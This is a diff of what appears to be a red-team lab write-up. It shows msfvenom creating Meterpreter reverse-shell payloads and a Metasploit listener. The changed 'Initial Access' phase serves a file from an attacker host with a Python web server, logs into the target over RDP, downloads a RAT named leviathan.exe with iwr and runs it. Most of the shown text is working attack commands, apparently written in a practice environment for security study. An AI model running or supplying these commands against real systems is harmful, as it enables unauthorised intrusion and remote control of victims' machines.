@@ -22,27 +22,30 @@ msfvenom -p windows/meterpreter/reverse_https LHOST=10.0.17.40 LPORT=15000 -f ex
 
 # Setting up the Listener
 use exploit/multi/handler
-set PAYLOAD windows/x64/meterpreter/reverse_https
+set PAYLOAD windows/meterpreter/reverse_https
 set LHOST 10.0.17.40
 set LPORT 14000
 exploit
 ```
 
 ### Phase 1: Initial Access
-**Vector:** Spearphishing Attachment (VBA Macro)
-**Premise:** A malicious PDF disguised as an invoice was delivered to the target user.
+**Vector:** Darknet Credential Simulation
+**Premise:** Infiltrating target VM through RDP in order to download malicious .exe.
 
 **Commands Used:**
 ```bash
-# Payload Generation
-msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=192.168.50.10 LPORT=443 -f exe -o payload.exe
+# Initiating Kali Web Server:
+python3 -m http.server 9001
 
-# Listener Setup
-use exploit/multi/handler
-set payload windows/x64/meterpreter/reverse_tcp
-set LHOST 192.168.50.10
-set LPORT 443
-run
+# Authenticating as champuser through RDP:
+xfreerdp3 /v:10.0.17.57 /u:champuser
+
+# Downloading RAT from Windows:
+iwr -uri https://10.0.17.40:9001/leviathan.exe -o C:\Users\champuser\Downloads\leviathan.exe
+
+# Running RAT from Windows:
+# After changing directory to C:\Users\champuser\Downloads:
+.\leviathan.exe
 ```
 
 **Session Output Analysis:**
